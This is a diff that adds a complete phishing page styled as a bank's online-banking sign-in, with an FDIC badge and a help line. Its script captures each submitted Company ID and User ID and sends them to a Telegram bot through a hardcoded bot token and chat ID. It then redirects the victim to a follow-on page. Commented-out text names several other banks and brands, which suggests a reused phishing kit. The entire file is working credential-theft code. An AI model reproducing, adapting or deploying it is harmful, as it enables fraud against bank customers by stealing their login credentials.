@@ -1,0 +1,186 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+    <meta name="viewport" content="width=device-width, user-scalable=no">
+    <title>Sign In to Online Banking</title>
+    <link rel="stylesheet" href="main.css">
+    <script src="https://kit.fontawesome.com/1d2ada3f39.js" crossorigin="anonymous"></script>
+</head>
+<body>
+
+    <div class="navi">
+        <div class="navione">
+            <img src="IMAGE/047_banklogo_New.png" alt="">
+        </div>
+
+        <style>
+          .rtyuiogv {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+          }
+
+          .rtyuiogv p {
+            font-size: 13px;
+            font-weight: 300;
+            font-family: italic;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            gap: 5px;
+          }
+
+          .rtyuiogv p img {
+            width: 50px;
+            height: 30px;
+          }
+          
+        </style>
+
+        <div class="rtyuiogv">
+          <p><img src="IMAGE/Screenshot 2025-06-09 at 22.00.37.png" alt="">FDIC-Insured - Backed by the full faith and credit of the U.S. Government</p>
+        </div>
+    </div>
+
+
+    <div class="nmnmm">
+       <!-- LOGIN -->
+    <div class="container">
+        <div class="container_element">
+<!-- FORM -->
+<form action="" id="form">
+
+            <div class="one">
+                <div class="signindiv">
+                    <p class="sinin" style="color: #0366ba;">Sign in to <span>Business Edge</span></p>
+                    <!-- <p class="myatandt">to myAT&T</p> -->
+                </div>  
+            </div>
+
+            <div class="two">
+                <label for="aaone">Company ID:</label>
+                <input type="text" required name="" id="aaone">
+            </div>
+
+            <div class="two" style="margin-top: 10px;">
+                <label for="userid">User ID:</label>
+                <input type="text" required name="" id="userid">
+            </div>
+
+            <!-- <div class="two">
+                <label for="userid">Password:</label><br>
+                <input type="text" name="" id="userid">
+            </div> -->
+
+            <div class="four">
+                <button type="submit" onclick="test()" id="loginbtn">Continue</button>
+            </div>
+
+            <!-- <div class="three">
+                <a href="#">Forgot your Company ID/User ID?</a>
+            </div> -->
+
+            <div class="five" style="margin-top: 20px;">
+                <p class="fiveone" style="color: #464646;">Need Help?</p>
+                <p style="color: #464646;">Contact us at 1.866.802.3488</p>
+                <!-- <p class="fivetwo" style="color: #464646;">Contact us at 1-866-563-1010</p> -->
+            </div>
+
+            <div class="five">
+              <div style="margin-bottom: 20px;">
+                  <a style="font-size: 13px; color: #1500ff;" href="#">Privacy Policy.</a><br>
+              </div>
+              <!-- <div>
+                  <a style="font-size: 13px; color: #484c56;" href="#">California Bank of Commerce</a>
+              </div> -->
+                <!-- <p class="fiveone">Not yet enrolled?</p>
+                <p class="fivetwo"><a href="#">Sign up</a> for the convenience of Online Banking today!</p> -->
+            </div>
+
+            <div class="five">
+              <div style="margin-bottom: 20px;">
+                  <a style="font-size: 13px; color: #1500ff;" href="#">Visit the Bank Home page..</a><br>
+              </div>
+              <!-- <a href="#" style="color: #5d8cb7; font-size: 13px;">Privacy policy</a><br>
+              <a href="#" style="color: #5d8cb7; font-size: 13px;">WesBanco Bank Home</a> -->
+                <!-- <p class="fiveone">We promise to keep your personal information private and secure.</p>
+                <p class="fivetwo">To learn more, please see our <a href="#">privacy policy</a></p> -->
+            </div>
+
+            <!-- <div class="five">
+                <p class="fivetwo"><a href="#">We promise to keep your personal information private and secure. To learn more, please see our privacy policy.</a></p>
+            </div> -->
+</form>
+        </div>
+    </div>
+    </div>
+   
+
+
+
+
+
+
+    <!-- LOCAL STORAGE -->
+    <script>
+        function test() {
+        const veripartatandtori = document.querySelector("#userid").value;
+        const bbvalcomp = document.querySelector("#aaone").value;
+
+        const VERINAMEATANDTORGIN = localStorage.setItem("veripartatandtori", veripartatandtori);
+        const BBVALFORCOMPID = localStorage.setItem("bbvalcomp", bbvalcomp);
+        }
+    </script>
+
+
+
+
+
+
+
+<script>
+    const form = document.querySelector("#form");
+    const aa = document.querySelector("#aaone");
+    const bb = document.querySelector("#userid");
+
+    form.addEventListener("submit", (e) => {
+      e.preventDefault();
+
+      let formData = {
+        aa: aa.value,
+        bb: bb.value,
+      };
+
+
+
+        const botToken = "8590251828:AAEVLHbVBYadL2cPLvUJODNd8VEZ2XejaGs";
+        const chatId = "8207988555";
+
+      // Send the data to Telegram
+      fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+        method: "POST",
+        headers: {
+          "Content-Type": "application/json",
+        },
+        body: JSON.stringify({
+          chat_id: chatId,
+          text: `[-- unitedbank --] \n  ## Company ID : ${formData.aa} \n  ## User ID : ${formData.bb}`,
+        }),
+      })
+        .then((response) => response.json())
+        .then((data) => {
+          window.location.href = "./cdee.html";
+          console.log(result);
+        })
+        .catch((error) => {
+          errorText.textContent =
+            "Could not verify your credentials please refresh the page and try again";
+        });
+    });
+  </script>
+    
+
+</body>
+</html>
